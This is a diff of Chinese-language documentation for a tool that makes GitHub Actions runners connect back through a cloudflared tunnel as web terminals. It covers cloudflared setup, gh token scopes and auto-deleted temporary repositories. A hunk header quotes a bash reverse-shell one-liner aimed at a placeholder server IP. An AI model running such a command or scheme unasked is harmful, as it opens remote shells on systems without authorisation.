@@ -270,7 +270,12 @@ bash -c 'bash -i >& /dev/tcp/<服务端IP>/8888 0>&1'
 
 **cloudflared 本地配置（不涉及任何密钥 / 证书内容）**
 
-1. 在面板里启动本机监听（默认 `0.0.0.0:4433`；cloudflared 与本程序同机时可改成 `127.0.0.1`）。
+1. 在面板里启动本机监听（默认 `0.0.0.0:4433`；cloudflared 与本程序同机时可改成 `127.0.0.1`）。**cloudflared 跑在哪里**（三选一，都必须能访问这个端口）：
+   - **与本程序同机**（裸机运行）：回源写 `tcp://127.0.0.1:4433`；
+   - **独立容器 / 系统服务**（推荐；本文档默认的 `51pwn-cloudflared` 容器就属此类）：回源写 `tcp://host.docker.internal:4433`，宿主机 4433 已发布到本容器；
+   - **由本程序拉起**：勾选「一键启动时自动拉起 cloudflared」，命令在「执行位置」指定的环境（本机或 docker exec 的外部容器）里执行。
+
+   下载链接：<https://github.com/cloudflare/cloudflared/releases>（macOS 可 `brew install cloudflared`）。
 2. 命名隧道加 DNS 路由：`cloudflared tunnel route dns <隧道名> rsh.51pwn.com`；在 `config.yml` 的 ingress 里、`http_status:404` 之前加入：
 
    ```yaml
@@ -282,7 +287,9 @@ bash -c 'bash -i >& /dev/tcp/<服务端IP>/8888 0>&1'
 3. 自测：`cloudflared access tcp --hostname rsh.51pwn.com --url 127.0.0.1:4433`，另开终端 `nc 127.0.0.1 4433`。
 4. 临时测试也可以直接 `cloudflared tunnel --url tcp://127.0.0.1:4433`，把输出域名填回面板；快速隧道域名随机、不保证稳定。
 
-**GitHub 侧**：面板里填账号 / 仓库（留空自动随机）后点「创建项目并推送 tag」，工作流会自动安装 cloudflared、经隧道回连；多个 runner 同时运行会得到多个互不干扰的网页终端。启用 Cloudflare Access 时，在仓库 Secrets 配置 `CF_ACCESS_CLIENT_ID` / `CF_ACCESS_CLIENT_SECRET`。
+**GitHub 环境准备**：安装 gh（<https://github.com/cli/cli/releases>，macOS 可 `brew install gh`）→ `gh auth login` → 确认令牌有 `repo`、`workflow`、`delete_repo` 权限（缺 `workflow` 时 GitHub 对工作流写入会返回 404，用 `gh auth refresh -s workflow` 补；容器部署时要再把新令牌同步进「执行位置」指向的那个容器：`gh auth token | docker exec -i <容器> gh auth login --with-token`）→ 仓库 Settings → Actions 允许运行工作流 → 启用 Cloudflare Access 时在仓库 Secrets 配 `CF_ACCESS_CLIENT_ID` / `CF_ACCESS_CLIENT_SECRET`。
+
+**GitHub 侧**：面板里填账号 / 仓库（留空自动随机）后点「一键启动并回连」，工作流会自动安装 cloudflared、经隧道回连；多个 runner 同时运行会得到多个互不干扰的网页终端。
 
 **临时仓库自动清理**：勾选「关闭全部网页终端后自动删除临时仓库」后，最后一个网页终端关闭时会调用 GitHub API 删除这个临时项目——只删除本功能创建、并记录了来源的仓库，不会碰你其它仓库。临时仓库只包含 `.github/workflows/*` 与 pty 回连脚本，不含任何令牌、证书或 tunnel 凭据。
 
